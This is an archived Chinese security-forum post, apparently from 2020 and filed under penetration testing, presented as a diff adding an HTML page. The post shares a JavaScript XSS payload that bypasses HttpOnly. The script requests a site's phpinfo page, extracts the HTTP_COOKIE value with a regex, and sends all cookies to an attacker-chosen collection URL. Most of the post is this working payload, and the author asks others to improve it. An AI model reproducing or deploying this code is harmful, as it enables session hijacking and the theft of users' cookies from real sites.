@@ -1,0 +1,163 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>特定情况下phpinfo获取cookie（突破）httponly</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>特定情况下phpinfo获取cookie（突破）httponly</h1>
+
+<div class="meta">
+
+作者：hr9999s
+
+<br>
+
+发布时间：2020-04-13 00:10:05
+
+<br>
+
+浏览：7894
+
+&nbsp;&nbsp;
+
+评论：29
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">特定情况下phpinfo获取cookie（突破）httponly</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-04-13 00:10:05</span>
+<span class="meta_comments"><a href="articles-55912.html#comments">29</a></span>
+                        <span class="meta_author"><a href="members-profile-13503.html" title="hr9999s" rel="author" class="article-meta-data"><i class="fa fa-user"></i>hr9999s</a></span>
+                        <span class="meta_eyes">7894</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">这个模块是之前收集的 实现 是实现了 可是有点不完善纳 有大佬给改改吗<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/20041300095a2bab540efb291b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/20041300095a2bab540efb291b.png" class="size-full visible animated" width="480px"></a></div><br>
+模块代码<br>
+<br>
+function createXmlHttp() {<br>
+&nbsp; &nbsp; if (window.XMLHttpRequest) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp; xmlHttp = new XMLHttpRequest();&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp;&nbsp; &nbsp; xmlHttp = new ActiveXObject("Microsoft.XMLHTTP");<br>
+&nbsp; &nbsp; }<br>
+}<br>
+function getS() {<br>
+&nbsp; &nbsp; var Url = 'PHPinfo的地址';<br>
+&nbsp; &nbsp; createXmlHttp();<br>
+&nbsp; &nbsp; xmlHttp.onreadystatechange = writeS; <br>
+&nbsp; &nbsp; xmlHttp.open("GET", Url, true);<br>
+&nbsp; &nbsp; xmlHttp.send(null);<br>
+}<br>
+function writeS() {<br>
+&nbsp; &nbsp; if (xmlHttp.readyState == 4) {<br>
+&nbsp; &nbsp;&nbsp;&nbsp;var x = xmlHttp.responseText.match(/&lt;td[^&lt;&gt;]+?&gt;_SERVER\["HTTP_COOKIE"\]&lt;\/td&gt;&lt;td[^&lt;&gt;]+?&gt;([\w\W]+?)&lt;\/td&gt;/);<br>
+&nbsp; &nbsp;&nbsp;&nbsp;if (x){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;var url = "自己收取cookie的地址" + x; //x 为带httponly cookie的所有cookie<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;createXmlHttp();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;xmlHttp.open("GET", url, true);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;xmlHttp.send(null);&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp; }&nbsp; &nbsp; <br>
+&nbsp; &nbsp; }<br>
+}<br>
+getS();</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13503.html"><span>hr9999s</span></a><span class="posts">篇文章</span><span class="posts">篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
